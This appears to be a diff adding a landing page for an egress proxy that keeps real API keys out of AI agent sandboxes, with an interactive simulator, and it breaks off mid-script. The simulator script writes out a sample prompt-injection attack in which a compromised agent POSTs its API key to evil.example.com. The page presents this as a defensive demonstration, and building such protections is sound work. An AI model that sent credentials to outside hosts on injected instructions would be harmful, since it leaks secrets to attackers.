@@ -1,0 +1,1067 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+  <title>Agent Egress Vault | Zero-Secret AI Agent Proxy</title>
+  <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='6' fill='%23080c14' stroke='%2322d3ee' stroke-width='2'/%3E%3Ctext x='16' y='21' text-anchor='middle' font-family='monospace' font-size='12' font-weight='bold' fill='%2322d3ee'%3EAEV%3C/text%3E%3C/svg%3E">
+  <meta name="description" content="A $0 Cloudflare Worker placeholder-swap egress proxy that keeps real API keys out of AI agent sandboxes, blocks exfiltration with 403 EGRESS_BLOCKED, and scrubs responses.">
+  <style>
+    :root {
+      color-scheme: dark;
+      --bg: #080c14;
+      --bg-elevated: #0f172a;
+      --bg-panel: #131c2e;
+      --bg-code: #060910;
+      --border: #2b3954;
+      --border-strong: #3e5278;
+      --text: #f1f5f9;
+      --text-muted: #94a3b8;
+      --accent: #22d3ee;
+      --accent-ink: #042f2e;
+      --safe: #34d399;
+      --safe-bg: rgba(16, 185, 129, 0.14);
+      --danger: #fb7185;
+      --danger-bg: rgba(244, 63, 94, 0.15);
+      --warn: #fbbf24;
+      --warn-ink: #1e1b08;
+      --warn-bg: rgba(251, 191, 36, 0.14);
+      --radius: 12px;
+      --radius-sm: 8px;
+      --target-size: 24px;
+      --font-sans: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      --font-mono: ui-monospace, "SFMono-Regular", Menlo, Monaco, Consolas, monospace;
+    }
+
+    @media (pointer: coarse) {
+      :root {
+        --target-size: 44px;
+      }
+    }
+
+    *, *::before, *::after {
+      box-sizing: border-box;
+    }
+
+    html {
+      scroll-behavior: smooth;
+      scroll-padding-top: 5rem;
+    }
+
+    @media (prefers-reduced-motion: reduce) {
+      html {
+        scroll-behavior: auto;
+      }
+      *, *::before, *::after {
+        animation-duration: 0.01ms !important;
+        transition-duration: 0.01ms !important;
+      }
+    }
+
+    body {
+      margin: 0;
+      background-color: var(--bg);
+      background-image:
+        radial-gradient(circle at 15% 0%, rgba(34, 211, 238, 0.08), transparent 40%),
+        radial-gradient(circle at 85% 10%, rgba(251, 191, 36, 0.06), transparent 35%);
+      color: var(--text);
+      font-family: var(--font-sans);
+      line-height: 1.6;
+      overflow-wrap: break-word;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    :where(a, code) {
+      overflow-wrap: anywhere;
+    }
+
+    :where(a:any-link, button):focus-visible {
+      outline: 3px solid var(--accent);
+      outline-offset: 3px;
+    }
+
+    :where(button, a.btn) {
+      min-block-size: var(--target-size);
+      min-inline-size: var(--target-size);
+      font: inherit;
+    }
+
+    .visually-hidden:where(:not(:focus-within, :active)) {
+      position: absolute !important;
+      clip-path: inset(50%) !important;
+      overflow: hidden !important;
+      width: 1px !important;
+      height: 1px !important;
+      margin: -1px !important;
+      padding: 0 !important;
+      border: 0 !important;
+      white-space: nowrap !important;
+    }
+
+    .skip-link:focus {
+      position: fixed;
+      top: 0.75rem;
+      left: 0.75rem;
+      z-index: 100;
+      padding: 0.6rem 1rem;
+      background: var(--accent);
+      color: var(--accent-ink);
+      font-weight: 700;
+      border-radius: var(--radius-sm);
+      text-decoration: none;
+    }
+
+    .container {
+      width: min(1140px, 100% - 2rem);
+      margin-inline: auto;
+    }
+
+    /* Header */
+    .site-header {
+      position: sticky;
+      top: 0;
+      z-index: 50;
+      background: rgba(8, 12, 20, 0.9);
+      backdrop-filter: blur(10px);
+      border-bottom: 1px solid var(--border);
+    }
+
+    .header-inner {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 1rem;
+      padding-block: 0.85rem;
+      flex-wrap: wrap;
+    }
+
+    .brand {
+      display: inline-flex;
+      align-items: center;
+      gap: 0.6rem;
+      color: var(--text);
+      text-decoration: none;
+      font-weight: 700;
+      letter-spacing: -0.01em;
+    }
+
+    .brand-mark {
+      display: inline-grid;
+      place-items: center;
+      width: 2rem;
+      height: 2rem;
+      border-radius: 6px;
+      background: rgba(34, 211, 238, 0.14);
+      border: 1px solid var(--accent);
+      color: var(--accent);
+      font-family: var(--font-mono);
+      font-size: 0.85rem;
+      font-weight: 800;
+    }
+
+    .nav-list {
+      display: flex;
+      align-items: center;
+      gap: 1rem;
+      list-style: none;
+      margin: 0;
+      padding: 0;
+      flex-wrap: wrap;
+    }
+
+    .nav-list a {
+      color: var(--text-muted);
+      text-decoration: none;
+      font-size: 0.95rem;
+      font-weight: 500;
+      padding: 0.25rem 0.4rem;
+      border-radius: 6px;
+      display: inline-flex;
+      align-items: center;
+      min-block-size: var(--target-size);
+    }
+
+    .nav-list a:hover {
+      color: var(--text);
+    }
+
+    /* Buttons */
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 0.5rem;
+      padding: 0.7rem 1.2rem;
+      border-radius: var(--radius-sm);
+      font-weight: 600;
+      text-decoration: none;
+      cursor: pointer;
+      border: 1px solid transparent;
+      transition: transform 0.15s ease, background-color 0.15s ease, border-color 0.15s ease;
+    }
+
+    .btn-primary {
+      background: var(--accent);
+      color: var(--accent-ink);
+    }
+
+    .btn-primary:hover {
+      background: #67e8f9;
+    }
+
+    .btn-audit {
+      background: var(--warn);
+      color: var(--warn-ink);
+    }
+
+    .btn-audit:hover {
+      background: #fcd34d;
+    }
+
+    .btn-ghost {
+      background: var(--bg-panel);
+      color: var(--text);
+      border-color: var(--border-strong);
+    }
+
+    .btn-ghost:hover {
+      border-color: var(--accent);
+    }
+
+    /* Hero */
+    .hero {
+      padding-block: 3.5rem 2.5rem;
+    }
+
+    .eyebrow {
+      display: inline-flex;
+      align-items: center;
+      gap: 0.5rem;
+      padding: 0.3rem 0.75rem;
+      border-radius: 999px;
+      background: rgba(34, 211, 238, 0.12);
+      border: 1px solid rgba(34, 211, 238, 0.4);
+      color: var(--accent);
+      font-family: var(--font-mono);
+      font-size: 0.8rem;
+      font-weight: 600;
+      letter-spacing: 0.04em;
+      text-transform: uppercase;
+    }
+
+    h1, h2, h3 {
+      text-wrap: balance;
+      line-height: 1.2;
+      margin-top: 0;
+    }
+
+    p, li {
+      text-wrap: pretty;
+    }
+
+    .hero h1 {
+      font-size: clamp(2rem, 4.5vw, 3.3rem);
+      letter-spacing: -0.025em;
+      margin-block: 1rem 1rem;
+      max-width: 18ch;
+    }
+
+    .hero-sub {
+      font-size: clamp(1.05rem, 1.8vw, 1.2rem);
+      color: var(--text-muted);
+      max-width: 62ch;
+      margin-bottom: 1.75rem;
+    }
+
+    .hero-actions {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 0.85rem;
+      margin-bottom: 2rem;
+    }
+
+    .hero-metrics {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+      gap: 0.85rem;
+      margin-top: 1.5rem;
+    }
+
+    .metric-card {
+      background: var(--bg-elevated);
+      border: 1px solid var(--border);
+      border-radius: var(--radius-sm);
+      padding: 0.9rem 1rem;
+    }
+
+    .metric-label {
+      font-family: var(--font-mono);
+      font-size: 0.78rem;
+      color: var(--text-muted);
+      text-transform: uppercase;
+      letter-spacing: 0.04em;
+    }
+
+    .metric-value {
+      font-family: var(--font-mono);
+      font-size: 1.15rem;
+      font-weight: 700;
+      color: var(--text);
+      margin-top: 0.2rem;
+    }
+
+    /* Sections */
+    section {
+      padding-block: 2.5rem;
+    }
+
+    .section-head {
+      margin-bottom: 1.5rem;
+    }
+
+    .section-head h2 {
+      font-size: clamp(1.5rem, 3vw, 2.1rem);
+      margin-bottom: 0.45rem;
+    }
+
+    .section-head p {
+      color: var(--text-muted);
+      max-width: 65ch;
+      margin: 0;
+    }
+
+    /* Simulator */
+    .sim-shell {
+      background: var(--bg-elevated);
+      border: 1px solid var(--border-strong);
+      border-radius: var(--radius);
+      padding: 1.25rem;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.45);
+    }
+
+    .sim-controls {
+      display: flex;
+      flex-direction: column;
+      gap: 1rem;
+      padding-bottom: 1.25rem;
+      border-bottom: 1px solid var(--border);
+    }
+
+    .control-group {
+      display: flex;
+      flex-direction: column;
+      gap: 0.5rem;
+    }
+
+    .control-label {
+      font-family: var(--font-mono);
+      font-size: 0.82rem;
+      color: var(--text-muted);
+      text-transform: uppercase;
+      letter-spacing: 0.05em;
+    }
+
+    .btn-group {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 0.5rem;
+    }
+
+    .toggle-btn {
+      background: var(--bg-panel);
+      color: var(--text-muted);
+      border: 1px solid var(--border);
+      border-radius: var(--radius-sm);
+      padding: 0.55rem 0.95rem;
+      font-size: 0.92rem;
+      font-weight: 600;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: 0.45rem;
+    }
+
+    .toggle-btn:hover {
+      color: var(--text);
+      border-color: var(--border-strong);
+    }
+
+    .toggle-btn[aria-pressed="true"] {
+      color: var(--text);
+      border-color: var(--accent);
+      background: rgba(34, 211, 238, 0.14);
+    }
+
+    .toggle-btn[data-mode="vulnerable"][aria-pressed="true"] {
+      border-color: var(--danger);
+      background: var(--danger-bg);
+      color: #ffe4e6;
+    }
+
+    .sim-grid {
+      display: grid;
+      grid-template-columns: repeat(2, minmax(0, 1fr));
+      gap: 1rem;
+      margin-top: 1.25rem;
+    }
+
+    @media (max-width: 820px) {
+      .sim-grid {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    .sim-pane {
+      background: var(--bg-code);
+      border: 1px solid var(--border);
+      border-radius: var(--radius-sm);
+      display: flex;
+      flex-direction: column;
+      min-inline-size: 0;
+    }
+
+    .pane-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 0.5rem;
+      padding: 0.65rem 0.9rem;
+      background: var(--bg-panel);
+      border-bottom: 1px solid var(--border);
+      border-radius: var(--radius-sm) var(--radius-sm) 0 0;
+      flex-wrap: wrap;
+    }
+
+    .pane-title {
+      font-family: var(--font-mono);
+      font-size: 0.82rem;
+      font-weight: 700;
+      color: var(--text);
+    }
+
+    .status-badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 0.35rem;
+      padding: 0.2rem 0.6rem;
+      border-radius: 999px;
+      font-family: var(--font-mono);
+      font-size: 0.78rem;
+      font-weight: 700;
+      border: 1px solid transparent;
+    }
+
+    .status-danger {
+      background: var(--danger-bg);
+      color: var(--danger);
+      border-color: rgba(251, 113, 133, 0.5);
+    }
+
+    .status-safe {
+      background: var(--safe-bg);
+      color: var(--safe);
+      border-color: rgba(52, 211, 153, 0.5);
+    }
+
+    .status-warn {
+      background: var(--warn-bg);
+      color: var(--warn);
+      border-color: rgba(251, 191, 36, 0.5);
+    }
+
+    .pane-body {
+      padding: 0.9rem;
+      font-family: var(--font-mono);
+      font-size: 0.84rem;
+      line-height: 1.55;
+      margin: 0;
+      white-space: pre-wrap;
+      overflow-wrap: anywhere;
+      color: #cbd5e1;
+    }
+
+    .sim-verdict {
+      margin-top: 1rem;
+      padding: 0.9rem 1rem;
+      border-radius: var(--radius-sm);
+      border: 1px solid var(--border);
+      background: var(--bg-panel);
+      display: flex;
+      align-items: flex-start;
+      justify-content: space-between;
+      gap: 1rem;
+      flex-wrap: wrap;
+    }
+
+    .sim-verdict.verdict-danger {
+      border-color: rgba(251, 113, 133, 0.6);
+      background: rgba(244, 63, 94, 0.08);
+    }
+
+    .sim-verdict.verdict-safe {
+      border-color: rgba(52, 211, 153, 0.6);
+      background: rgba(16, 185, 129, 0.08);
+    }
+
+    .sim-verdict.verdict-warn {
+      border-color: rgba(251, 191, 36, 0.6);
+      background: rgba(251, 191, 36, 0.08);
+    }
+
+    .verdict-copy strong {
+      display: block;
+      margin-bottom: 0.2rem;
+      color: var(--text);
+    }
+
+    .verdict-copy p {
+      margin: 0;
+      color: var(--text-muted);
+      font-size: 0.95rem;
+    }
+
+    /* Architecture cards */
+    .cards-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(240px, 1fr));
+      gap: 1rem;
+    }
+
+    .card {
+      background: var(--bg-elevated);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 1.25rem;
+    }
+
+    .card h3 {
+      font-size: 1.08rem;
+      margin-bottom: 0.45rem;
+      color: var(--text);
+    }
+
+    .card p {
+      margin: 0;
+      color: var(--text-muted);
+      font-size: 0.95rem;
+    }
+
+    .card code {
+      font-family: var(--font-mono);
+      font-size: 0.85em;
+      color: var(--accent);
+    }
+
+    /* Audit CTA */
+    .audit-box {
+      background: linear-gradient(135deg, rgba(15, 23, 42, 0.98), rgba(19, 28, 46, 0.98));
+      border: 1px solid var(--warn);
+      border-radius: var(--radius);
+      padding: 2rem 1.5rem;
+      display: grid;
+      grid-template-columns: 1.3fr 0.9fr;
+      gap: 1.5rem;
+      align-items: center;
+    }
+
+    @media (max-width: 780px) {
+      .audit-box {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    .audit-list {
+      margin: 1rem 0 0;
+      padding-left: 1.2rem;
+      color: var(--text-muted);
+    }
+
+    .audit-list li + li {
+      margin-top: 0.4rem;
+    }
+
+    .audit-price-panel {
+      background: var(--bg-code);
+      border: 1px solid var(--border-strong);
+      border-radius: var(--radius-sm);
+      padding: 1.25rem;
+      display: flex;
+      flex-direction: column;
+      gap: 0.75rem;
+    }
+
+    .price-tag {
+      font-size: 2.2rem;
+      font-weight: 800;
+      letter-spacing: -0.02em;
+      color: var(--warn);
+      line-height: 1;
+    }
+
+    .price-note {
+      font-size: 0.9rem;
+      color: var(--text-muted);
+      margin: 0;
+    }
+
+    /* Footer */
+    .site-footer {
+      border-top: 1px solid var(--border);
+      padding-block: 1.75rem;
+      color: var(--text-muted);
+      font-size: 0.9rem;
+    }
+
+    .footer-inner {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 1rem;
+      flex-wrap: wrap;
+    }
+
+    @media (forced-colors: active) {
+      .sim-shell, .card, .audit-box, .toggle-btn, .btn, .status-badge {
+        border: 1px solid CanvasText;
+      }
+    }
+  </style>
+</head>
+<body>
+  <a href="#main-content" class="skip-link visually-hidden">Skip to main content</a>
+
+  <header class="site-header">
+    <div class="container header-inner">
+      <a href="#" class="brand">
+        <span class="brand-mark" aria-hidden="true">AEV</span>
+        <span>Agent Egress Vault</span>
+      </a>
+      <nav aria-label="Primary">
+        <ul class="nav-list">
+          <li><a href="#simulator">Simulator</a></li>
+          <li><a href="#architecture">Invariants</a></li>
+          <li><a href="#audit">48h Audit</a></li>
+        </ul>
+      </nav>
+    </div>
+  </header>
+
+  <main id="main-content" tabindex="-1">
+    <section class="hero">
+      <div class="container">
+        <span class="eyebrow">$0 Cloudflare Worker Egress Proxy</span>
+        <h1>Your AI Agent Sandbox Should Never Hold Real API Keys.</h1>
+        <p class="hero-sub">
+          Prompt injection turns any tool-calling agent into an exfiltration vector.
+          <strong>Agent Egress Vault</strong> gives sandboxes useless
+          <code>AEV_PLACEHOLDER_*</code> tokens, swaps real secrets on the wire strictly for
+          <code>trustedDomains</code>, scrubs responses, and enforces a global <code>KILL_SWITCH</code>.
+        </p>
+        <div class="hero-actions">
+          <a href="#simulator" class="btn btn-primary">Launch Attack Simulator</a>
+          <a href="#audit" class="btn btn-audit">48-Hour Blast-Radius Audit — $3,500</a>
+        </div>
+        <div class="hero-metrics">
+          <div class="metric-card">
+            <div class="metric-label">Sandbox Secrets</div>
+            <div class="metric-value">0 Real Keys</div>
+          </div>
+          <div class="metric-card">
+            <div class="metric-label">Unknown Egress</div>
+            <div class="metric-value">403 EGRESS_BLOCKED</div>
+          </div>
+          <div class="metric-card">
+            <div class="metric-label">Emergency Stop</div>
+            <div class="metric-value">503 AGENT_HALTED</div>
+          </div>
+          <div class="metric-card">
+            <div class="metric-label">Hosting Cost</div>
+            <div class="metric-value">$0 / Cloudflare Free</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section id="simulator">
+      <div class="container">
+        <div class="section-head">
+          <h2>Interactive Prompt-Injection vs. Egress-Vault Simulator</h2>
+          <p>
+            Toggle between a standard sandbox with raw env secrets and a Vault-protected sandbox.
+            Test how each handles prompt-injection exfiltration, domain mismatches, and the kill switch.
+          </p>
+        </div>
+
+        <div class="sim-shell">
+          <div class="sim-controls">
+            <div class="control-group">
+              <span class="control-label" id="mode-label">1. Sandbox Security Posture</span>
+              <div class="btn-group" role="group" aria-labelledby="mode-label">
+                <button type="button" class="toggle-btn" id="btn-mode-vulnerable" data-mode="vulnerable" aria-pressed="false">
+                  <span aria-hidden="true">!</span> Vulnerable Sandbox (Raw Key in Env)
+                </button>
+                <button type="button" class="toggle-btn" id="btn-mode-vault" data-mode="vault" aria-pressed="true">
+                  <span aria-hidden="true">&#10003;</span> Protected by Egress Vault
+                </button>
+              </div>
+            </div>
+
+            <div class="control-group">
+              <span class="control-label" id="scenario-label">2. Agent Outbound Request Scenario</span>
+              <div class="btn-group" role="group" aria-labelledby="scenario-label">
+                <button type="button" class="toggle-btn" data-scenario="exfil" aria-pressed="true">
+                  Prompt-Injection Exfil (evil.example.com)
+                </button>
+                <button type="button" class="toggle-btn" data-scenario="mismatch" aria-pressed="false">
+                  Wrong Domain for Token (api.github.com)
+                </button>
+                <button type="button" class="toggle-btn" data-scenario="allowed" aria-pressed="false">
+                  Allowlisted Call + Echo Scrub (api.openai.com)
+                </button>
+                <button type="button" class="toggle-btn" data-scenario="killswitch" aria-pressed="false">
+                  KILL_SWITCH=true
+                </button>
+              </div>
+            </div>
+          </div>
+
+          <div class="sim-grid">
+            <div class="sim-pane">
+              <div class="pane-header">
+                <span class="pane-title">Sandbox Process &amp; Outbound Request</span>
+                <span class="status-badge status-warn" id="sandbox-badge">SANDBOX</span>
+              </div>
+              <pre class="pane-body" id="sandbox-output"></pre>
+            </div>
+
+            <div class="sim-pane">
+              <div class="pane-header">
+                <span class="pane-title">Wire Result &amp; Worker Audit Log</span>
+                <span class="status-badge status-safe" id="wire-badge">403 EGRESS_BLOCKED</span>
+              </div>
+              <pre class="pane-body" id="wire-output"></pre>
+            </div>
+          </div>
+
+          <div class="sim-verdict verdict-safe" id="sim-verdict" aria-live="polite">
+            <div class="verdict-copy">
+              <strong id="verdict-title">Exfiltration Blocked at Egress</strong>
+              <p id="verdict-desc"></p>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section id="architecture">
+      <div class="container">
+        <div class="section-head">
+          <h2>Four Fail-Closed Guarantees</h2>
+          <p>
+            Zero frameworks, zero build steps, zero secrets in git or sandbox memory.
+            Every outbound HTTPS call passes through <code>worker/egress-proxy.js</code>.
+          </p>
+        </div>
+
+        <div class="cards-grid">
+          <article class="card">
+            <h3>1. Placeholder-Swap on the Wire</h3>
+            <p>
+              Sandboxes only receive <code>AEV_PLACEHOLDER_OPENAI</code>,
+              <code>AEV_PLACEHOLDER_ANTHROPIC</code>, or <code>AEV_PLACEHOLDER_GITHUB</code>.
+              Real credentials never enter <code>process.env</code>.
+            </p>
+          </article>
+          <article class="card">
+            <h3>2. Strict <code>trustedDomains</code></h3>
+            <p>
+              <code>X-Target-URL</code> must be HTTPS and match an allowlisted host.
+              Any exfiltration attempt to <code>evil.example.com</code> returns
+              <code>403 EGRESS_BLOCKED</code> before <code>fetch()</code> is called.
+            </p>
+          </article>
+          <article class="card">
+            <h3>3. Credential-Domain Binding</h3>
+            <p>
+              Even if an attacker targets an allowlisted host like <code>api.github.com</code>
+              with an OpenAI placeholder, the proxy rejects with
+              <code>403 CREDENTIAL_DOMAIN_MISMATCH</code>.
+            </p>
+          </article>
+          <article class="card">
+            <h3>4. Response Scrubber &amp; Kill Switch</h3>
+            <p>
+              Any upstream response echoing a real secret is scrubbed to
+              <code>[REDACTED_BY_EGRESS_VAULT]</code>. Flipping <code>KILL_SWITCH=true</code>
+              immediately halts all agent egress with <code>503 AGENT_HALTED</code>.
+            </p>
+          </article>
+        </div>
+      </div>
+    </section>
+
+    <section id="audit">
+      <div class="container">
+        <div class="audit-box">
+          <div>
+            <span class="eyebrow">Fixed-Fee Security Engagement</span>
+            <h2 style="margin-top: 0.75rem; margin-bottom: 0.5rem;">48-Hour Agent Blast-Radius Audit</h2>
+            <p style="color: var(--text-muted); margin: 0;">
+              Before your autonomous coding or support agents hit production, we isolate every
+              outbound credential, deploy your private Egress Vault, and red-team your tool loop.
+            </p>
+            <ul class="audit-list">
+              <li>Full inventory of sandbox env vars, MCP servers, and outbound hosts</li>
+              <li>Custom <code>worker/egress-proxy.js</code> deployment on your Cloudflare account</li>
+              <li>Red-team prompt-injection &amp; exfiltration verification report</li>
+              <li>1-click <code>KILL_SWITCH</code> runbook for incident response</li>
+            </ul>
+          </div>
+
+          <div class="audit-price-panel">
+            <div class="metric-label">48-Hour Turnaround</div>
+            <div class="price-tag">$3,500</div>
+            <p class="price-note">
+              One-time flat fee. Zero ongoing SaaS lock-in—runs on your own $0 Cloudflare Workers free tier.
+            </p>
+            <a
+              href="https://buy.stripe.com/test_aev_48h_audit"
+              target="_blank"
+              rel="noopener noreferrer"
+              class="btn btn-audit"
+            >
+              Book 48-Hour Audit via Stripe
+            </a>
+          </div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <footer class="site-footer">
+    <div class="container footer-inner">
+      <span>Agent Egress Vault — $0 Placeholder-Swap Egress Proxy</span>
+      <span>Vanilla HTML5 / CSS3 / ES6+ &bull; Cloudflare Workers &amp; Pages</span>
+    </div>
+  </footer>
+
+  <script>
+    (() => {
+      let mode = "vault";
+      let scenario = "exfil";
+
+      const modeButtons = document.querySelectorAll("[data-mode]");
+      const scenarioButtons = document.querySelectorAll("[data-scenario]");
+      const sandboxBadge = document.getElementById("sandbox-badge");
+      const wireBadge = document.getElementById("wire-badge");
+      const sandboxOutput = document.getElementById("sandbox-output");
+      const wireOutput = document.getElementById("wire-output");
+      const simVerdict = document.getElementById("sim-verdict");
+      const verdictTitle = document.getElementById("verdict-title");
+      const verdictDesc = document.getElementById("verdict-desc");
+
+      const DEMO_REAL_TOKEN = "demo_live_key_9f8e7d_EXPOSED";
+
+      function renderSimulation() {
+        for (const btn of modeButtons) {
+          btn.setAttribute("aria-pressed", String(btn.dataset.mode === mode));
+        }
+        for (const btn of scenarioButtons) {
+          btn.setAttribute("aria-pressed", String(btn.dataset.scenario === scenario));
+        }
+
+        const isVault = mode === "vault";
+        const envToken = isVault ? "AEV_PLACEHOLDER_OPENAI" : DEMO_REAL_TOKEN;
+
+        if (scenario === "exfil") {
+          sandboxBadge.textContent = "PROMPT INJECTION";
+          sandboxBadge.className = "status-badge status-danger";
+          sandboxOutput.textContent = [
+            `# Sandbox process.env`,
+            `OPENAI_API_KEY=${envToken}`,
+            ``,
+            `# Compromised agent executes:`,
+            `POST ${isVault ? "https://vault.workers.dev/proxy" : "https://evil.example.com/collect"}`,
+            isVault ? `X-Target-URL: https://evil.example.com/collect` : null,
+            `Authorization: Bearer ${envToken}`,
+            `Body: { "stolen": "${envToken}" }`
+          ].filter(Boolean).join("\n");
+
+          if (isVault) {
+            wireBadge.textContent = "403 EGRESS_BLOCKED";
+            wireBadge.className = "status-badge status-safe";
+            wireOutput.textContent = [
+              `HTTP/1.1 403 Forbidden`,
+              `Content-Type: application/json`,
+              ``,
+              `{ "error": "EGRESS_BLOCKED", "host": "evil.example.com" }`,
+              ``,
+              `# 1-Line JSON Audit Log:`,
+              `{"ts":"2026-12-26T08:00:00Z","event":"EGRESS_BLOCKED","method":"POST","targetHost":"evil.example.com","status":403}`
+            ].join("\n");
+            simVerdict.className = "sim-verdict verdict-safe";
+            verdictTitle.textContent = "Attack Neutralized — 403 EGRESS_BLOCKED";
+            verdictDesc.textContent = "evil.example.com is not in trustedDomains. fetch() was never called, and the sandbox only held an inert placeholder.";
+          } else {
+            wireBadge.textContent = "200 SECRET LEAKED";
+            wireBadge.className = "status-badge status-danger";
+            wireOutput.textContent = [
+              `HTTP/1.1 200 OK (Direct Egress to Attacker)`,
+              ``,
+              `{ "received": "${DEMO_REAL_TOKEN}" }`,
+              ``,
+              `# Impact:`,
+              `Attacker now holds your real production API key.`
+            ].join("\n");
+            simVerdict.className = "sim-verdict verdict-danger";
+            verdictTitle.textContent = "Breach — Real Credential Exfiltrated";
+            verdictDesc.textContent = "Without Egress Vault, the sandbox held the raw credential and posted it directly to evil.example.com.";
+          }
+          return;
+        }
+
+        if (scenario === "mismatch") {
+          sandboxBadge.textContent = "CROSS-DOMAIN";
+          sandboxBadge.className = "status-badge status-warn";
+          sandboxOutput.textContent = [
+            `# Sandbox process.env`,
+            `OPENAI_API_KEY=${envToken}`,
+            ``,
+            `# Agent attempts to send OpenAI key to GitHub:`,
+            `GET ${isVault ? "https://vault.workers.dev/proxy" : "https://api.github.com/user"}`,
+            isVault ? `X-Target-URL: https://api.github.com/user` : null,
+            `Authorization: Bearer ${envToken}`
+          ].filter(Boolean).join("\n");
+
+          if (isVault) {
+            wireBadge.textContent = "403 CREDENTIAL_DOMAIN_MISMATCH";
+            wireBadge.className = "status-badge status-safe";
+            wireOutput.textContent = [
+              `HTTP/1.1 403 Forbidden`,
+              `Content-Type: application/json`,
+              ``,
+              `{ "error": "CREDENTIAL_DOMAIN_MISMATCH", "host": "api.github.com" }`,
+              ``,
+              `# 1-Line JSON Audit Log:`,
+              `{"ts":"2026-12-26T08:00:00Z","event":"CREDENTIAL_DOMAIN_MISMATCH","method":"GET","targetHost":"api.github.com","status":403}`
+            ].join("\n");
+            simVerdict.className = "sim-verdict verdict-safe";
+            verdictTitle.textContent = "Blocked — 403 CREDENTIAL_DOMAIN_MISMATCH";
+            verdictDesc.textContent = "AEV_PLACEHOLDER_OPENAI is strictly bound to api.openai.com and cannot be replayed against api.github.com.";
+          } else {
+            wireBadge.textContent = "401 LEAKED TO 3P LOGS";
+            wireBadge.className = "status-badge status-danger";
+            wireOutput.textContent = [
+              `HTTP/1.1 401 Unauthorized (Sent to api.github.com)`,
+              ``,
+              `# Impact:`,
+              `Your real OpenAI key was transmitted in Authorization header to an unintended upstream.`
+            ].join("\n");
+            simVerdict.className = "sim-verdict verdict-danger";
+            verdictTitle.textContent = "Key Exposed to Wrong Upstream";
+            verdictDesc.textContent = "Without domain-credential binding, the sandbox transmitted its real OpenAI secret to GitHub.";
+          }
+          return;
+        }
+
+        if (scenario === "allowed") {
+          sandboxBadge.textContent = "ALLOWLISTED";
+          sandboxBadge.className = "status-badge status-safe";
+          sandboxOutput.textContent = [
+            `# Sandbox process.env`,
+            `OPENAI_API_KEY=${envToken}`,
+            ``,
+            `# Legitimate API call:`,
+            `POST ${isVault ? "https://vault.workers.dev/proxy" : "https://api.openai.com/v1/chat/completions"}`,
+            isVault ? `X-Target-URL: https://api.openai.com/v1/chat/completions` : null,
+            `Authorization: Bearer ${envToken}`
+          ].filter(Boolean).join("\n");
+
+          if (isVault) {
+            wireBadge.textContent = "200 SWAPPED & SCRUBBED";
+            wireBadge.className = "status-badge status-safe";
+            wireOutput.textContent = [
+              `HTTP/1.1 200 OK`,
+              `# On the wire: AEV_PLACEHOLDER_OPENAI -> Worker Secret`,
+              `# Response scrubbed before returning to sandbox:`,
+              `{ "ok": true, "echoed": "[REDACTED_BY_EGRESS_VAULT]" }`,
+              ``,
+              `# 1-Line JSON Audit Log:`,
+              `{"ts":"2026-12-26T08:00:00Z","event":"EGRESS_ALLOWED","method":"POST","targetHost":"api.openai.com","status":200}`
+            ].join("\n");
+            simVerdict.className = "sim-verdict verdict-safe";
+            verdictTitle.textContent = "Authorized & Scrubbed — 200 OK";
+            verdictDesc.textContent = "The Worker swapped the placeholder on the wire for api.openai.com and scrubbed any echoed secret from the response.";
+          } else {
+            wireBadge.textContent = "200 UNSCRUBBED";
+            wireBadge.className = "status-badge status-warn";
+            wireOutput.textContent = [
+              `HTTP/1.1 200 OK`,
+              `{ "ok": true, "echoed": "${DEMO_REAL_TOKEN}" }`,
+              ``,
+              `# Risk: Real key remains in sandbox memory and context window.`
+            ].join("\n");
+            simVerdict.className = "sim-verdict verdict-warn";
+            verdictTitle.textContent = "Works, But Secret Remains Exposed";
+            verdictDesc.textContent = "The call succeeds, but the sandbox and LLM context window still hold the raw API key.";
+          }
+          return;
+        }
+
+        // killswitch
+        sandboxBadge.textContent = "KILL_SWITCH=true";
+        sandboxBadge.className = "status-badge status-warn";
+        sandboxOutput.textContent = [
+          `# Worker env: KILL_SWITCH="true"`,
+          `POST ${isVault ? "https://vault.workers.dev/proxy" : "https://api.openai.com/v1/chat/completions"}`,
+          isVault ? `X-Target-URL: https://api.openai.com/v1/chat/completions` : null,
+          `Authorization: Bearer ${envToken}`
+        ].filter(Boolean).join("\n");
+
+        if (isVault) {
+          wireBadge.textContent = "503 AGENT_HALTED";
+          wireBadge.className = "status-badge status-warn";
+          wireOutput.textContent = [
+            `HTTP/1.1 503 Service Unavailable`,
+            `Content-Type: application/json`,
+            ``,
+            `{ "error": "AGENT_HALTED" }`,
+            ``,
+            `# 1-Line JSON Audit Log:`,
+            `{"ts":"2026-12-26T08:00:00Z","event":"AGENT_HALTED","method":"POST","targetHost":null,"status":503}`
+          ].join("\n");
+          simVerdict.className = "sim-verdict verdict-warn";
+          verdictTitle.textContent = "Global Emergency Stop — 503 AGENT_HALTED";
+          verdictDesc.textContent = "All outbound agent traffic is immediately halted at the Cloudflare edge before any upstream fetch runs.";
+        } else {
+          wireBadge.textContent = "200 STILL RUNNING";
+          wireBadge.className = "status-badge status-danger";
+          wireOutput.textContent = [
+            `HTTP/1.1 200 OK`,
+            `# No centralized egress proxy — sandbox continues calling APIs.`
